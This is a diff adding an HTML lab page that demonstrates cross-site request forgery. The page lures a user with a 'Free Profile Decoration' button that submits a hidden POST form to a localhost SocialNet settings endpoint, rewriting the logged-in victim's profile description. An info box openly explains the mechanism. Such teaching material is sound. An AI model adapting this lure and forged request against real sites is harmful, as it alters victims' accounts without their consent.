@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Profile Update Offer</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #f4b860 0%, #f78361 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .card {
+            background: white;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 12px 36px rgba(0, 0, 0, 0.22);
+            text-align: center;
+            max-width: 560px;
+        }
+        h1 {
+            color: #2d2d2d;
+            margin-bottom: 16px;
+        }
+        p {
+            color: #5a5a5a;
+            line-height: 1.6;
+        }
+        .btn {
+            display: inline-block;
+            margin-top: 18px;
+            background: #f26b4f;
+            color: white;
+            padding: 12px 28px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 16px;
+        }
+        .btn:hover {
+            background: #d85740;
+        }
+        .hidden-form {
+            display: none;
+        }
+        .info {
+            background: #fff6df;
+            padding: 14px;
+            border-radius: 6px;
+            margin-top: 18px;
+            color: #333;
+            font-size: 13px;
+            text-align: left;
+        }
+        code {
+            background: #f4f4f4;
+            padding: 2px 4px;
+            border-radius: 4px;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h1>Free Profile Decoration</h1>
+        <p>Click the button below to unlock a special profile style for your SocialNet account.</p>
+
+        <button class="btn" onclick="triggerCSRF()">Unlock Profile Style</button>
+
+        <div class="info">
+            <strong>[LAB INFO - CSRF Demo]</strong><br>
+            This page submits a hidden <code>POST</code> request to <code>/socialnet/setting.php</code>.<br>
+            If the victim is already logged in to SocialNet, their browser sends the session cookie automatically.<br>
+            The result is an unintended profile description update.
+        </div>
+    </div>
+
+    <form id="csrf-form" class="hidden-form" method="POST" action="http://localhost:8000/socialnet/setting.php">
+        <input type="hidden" name="description" value="This profile was updated through a CSRF demo page.">
+    </form>
+
+    <script>
+        function triggerCSRF() {
+            document.getElementById('csrf-form').submit();
+        }
+    </script>
+</body>
+</html>
